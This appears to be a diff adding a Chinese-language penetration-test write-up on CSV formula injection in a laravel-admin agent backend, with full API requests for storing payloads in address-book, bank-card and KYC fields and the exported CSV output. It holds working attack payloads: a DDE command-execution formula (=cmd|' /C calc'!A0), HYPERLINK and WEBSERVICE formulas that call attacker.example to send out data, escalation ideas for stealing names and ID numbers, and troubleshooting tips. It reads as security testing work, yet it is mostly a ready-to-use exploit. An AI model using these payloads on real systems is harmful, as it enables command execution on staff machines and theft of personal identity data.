@@ -1,0 +1,143 @@
+# CSV 电子表格公式注入（Spreadsheet Formula Injection / DDE）——laravel-admin adminlink 后台导出
+
+## 0. 一句话
+低权限会员可把以 `=` `+` `-` `@` 开头的字符串写进「用户可写、后台列表可看、可导出」的字段；
+代理/管理员在后台点导出后，CSV 单元格原样以公式字符起始（无 `'` / Tab / 空格前缀中和），
+用 Excel / WPS 打开导出文件即按公式解析。受害者是审阅导出文件的运营/管理员，不是写字段的人。
+
+实测目标形态：Laravel + z-song/laravel-admin 的代理工作台（路径 `/adminlink`，导出走 grid 的 `?_export_=all`），
+会员端为独立 `/api/*` 接口（token 认证）。
+同族站点里 `/adminlink/user-addresses`、`/adminlink/user-bank-cards`、`/adminlink/user-verifications` 三张 grid 均已命中。
+
+## 1. 前置条件
+1. 一个普通注册会员账号（可用代理后台的 `POST /adminlink/users/quick-create` 自建，或邀请码自助注册）。
+2. 该账号的前端 token：`POST /api/auth/login` → `data.token`。
+   **注意：后续请求头名是 `token`，不是 `Authorization: Bearer`；写错直接 401。**
+3. 该账号已设置交易密码（地址簿/银行卡写入的前置校验）：
+   `POST /api/security/account {"action":"trade_password",...}`
+4. 一个代理管理员会话（`/adminlink/auth/login` 拿 cookie），用于触发导出。
+
+## 2. 写入侧（低权限会员）
+### 2.1 取 token
+```
+POST /api/auth/login
+Content-Type: application/json
+
+{"account":"<user>","password":"<REDACTED>"}
+→ 200 {"status":"success","data":{"token":"<TOKEN>","user":{"id":...,"uid":...}}}
+```
+
+### 2.2 设交易密码
+```
+POST /api/security/account
+token: <TOKEN>
+Content-Type: application/json
+
+{"action":"trade_password","current_password":"<REDACTED>","password":"<REDACTED>","password_confirmation":"<REDACTED>"}
+→ 200 {"status":"success","data":{"updated":true,"trade_password_set":true}}
+```
+
+### 2.3 地址簿备注（label）——最顺手的一处
+```
+POST /api/address-book
+token: <TOKEN>
+Content-Type: application/json
+
+{"coin_id":"1","network":"TRC20","address":"TXXXX...0001","label":"=1+2444","trade_password":"<REDACTED>"}
+→ 200 {"status":"success","data":{"address":{"id":730,"label":"=1+2444"}}}
+```
+label 依次写下面每条都返回 200（服务端不做字符集白名单）：
+```
+=1+2444
++1+2444
+-2+2444
+@SUM(1+2444)
+=HYPERLINK("http://attacker.example/","x")
+=cmd|' /C calc'!A0
+```
+
+### 2.4 银行卡户名 / 银行名
+```
+POST /api/bank-cards
+token: <TOKEN>
+Content-Type: application/json
+
+{"account_holder":"=1+2444","bank_name":"=cmd|' /C calc'!A0","account_number":"6222...0001",
+ "branch_name":"x","branch_code":"001","bank_address":"x","remark":"=1+2444",
+ "country_code":"JP","currency_code":"JPY","trade_password":"<REDACTED>"}
+→ 200 {"status":"success","data":{"card":{"id":155,"account_holder":"=1+2444","bank_name":"=cmd|' /C calc'!A0"}}}
+```
+
+### 2.5 KYC 审核字段（真实姓名 / 证件号码）
+multipart，需带合法的证件图片字节（否则表单校验不过）：
+```
+POST /api/security/verification
+token: <TOKEN>
+Content-Type: multipart/form-data
+
+real_name==1+2444KYC
+country=CN
+document_type=id_card
+document_number==cmd|' /C calc'!A0
+document_front=@front.png;type=image/png
+document_back=@front.png;type=image/png
+selfie_document=@front.png;type=image/png
+→ 200 {"status":"success","data":{"submitted":true,"verification":{"id":1016,"status":"pending"}}}
+```
+
+## 3. 导出侧（代理管理员会话）
+```
+GET /adminlink/user-addresses?_export_=all
+Cookie: <代理会话>
+
+GET /adminlink/user-bank-cards?_export_=all
+Cookie: <代理会话>
+
+GET /adminlink/user-verifications?_export_=all
+Cookie: <代理会话>
+```
+返回 `Content-Type: text/csv; charset=UTF-8`，对应列原样输出：
+```
+...&nbsp;TXXXX...06",=1+2444,"2026-11-10 04:14:54"
+...&nbsp;TXXXX...05",-2+2444,"2026-11-10 04:14:52"
+...TXXXX...04",@SUM(1+2444),"2026-11-10 04:14:50"
+...TXXXX...03",+1+2444,"2026-11-10 04:14:47"
+...0x...0002","=HYPERLINK(""http://attacker.example/"",""x"")","2026-11-10 04:14:45"
+...TXXXX...02","=cmd|' /C calc'!A0","2026-11-10 04:14:43"
+
+# user-bank-cards:
+...1190788",<user>,=1+2444,"=cmd|' /C calc'!A0",...
+...1190788",<user>,+1+2444,@SUM(1+2444),...
+
+# user-verifications:
+1016,"<a ...&nbsp;1190788",<user>,=1+2444KYC,CN,身份证,"=cmd|' /C calc'!A0","<span class='label label-warning'>待审核</span>",...
+```
+
+## 4. 判据
+- **成立**：CSV 里该字段的第一个字符是 `=` `+` `-` `@`（前面没有 `'`、Tab、`\t`、空格）。
+- **不成立**：被中和成 `'=1+2444` / `" =1+2444"` / `\t=1+2444`，或导出把字段清洗掉。
+- 注意：`=cmd|'...` 与 `=HYPERLINK("...")` 因内含引号/逗号会被 CSV 用双引号整体包裹，
+  **这不等于中和**——Excel 解析时引号只是字段定界符，单元格内容仍以 `=` 起始，照样当公式执行。
+- 仅凭"原始 CSV 字节"判定注入成立；是否真的弹计算器/外连取决于 Excel 的 DDE/外链安全策略与版本，
+  验证时不要把「没弹窗」当作注入不成立。
+
+## 5. 组合与提权思路
+- `=HYPERLINK("http://attacker/","<可信文案>")` —— 诱导运营点击，带 Referer/UA 打回连，可做水坑或反查办公网。
+- `=cmd|' /C calc'!A0` —— 经典 DDE，Excel 允许 DDE 时直接执行本地命令（mimikatz/回连同理）。
+- `=WEBSERVICE("http://attacker/?"&A1)` 一类可做数据外带（导出文件含真实姓名/证件号/手机号时）。
+- KYC 导出含实名与证件号，公式注入的"回连"通道同样会把这些字段带出去，杀伤力高于单纯 XSS。
+
+## 6. 失败常见原因
+1. `Authorization: Bearer <token>` → 401。**必须**用 `token: <token>`。
+2. 没设交易密码 → 地址簿/银行卡返回失败。
+3. 代理会话过期或未带全 cookie → 导出 302 回登录页（laravel-admin 导出是 GET，但要走已认证会话）。
+4. KYC 表单 422：证件图片字段名/类型不对（`document_front`/`document_back`/`selfie_document` 按站点版本可能不同）。
+5. 只在前端录入界面试（有的站点前端会把首字符吃掉），要直接打 API 原始字段。
+6. 导出参数因版本而异：除 `?_export_=all`，也试 `?_export_=1`、`?export=1`、`?_export_=csv`；
+   某些 grid 页面 UI 上没有导出按钮，但 `_export_=all` 依然可用（隐藏导出通道），值得对每张 grid 盲试。
+
+## 7. 副作用与边界
+- 写入的是自己账号名下的数据，不改他人记录；导入到 CSV 的攻击载荷会留在库里，测试后建议清理。
+- 导出侧的租户作用域与列表一致（实测只见本代理名下数据），本结论不包含跨代理数据导出。
+- 隐藏导出通道（页面无按钮但 `_export_=all` 可导出）本身单独可记一条信息泄露：
+  KYC 页面 UI 未提供导出，接口却吐真实姓名/证件号码。
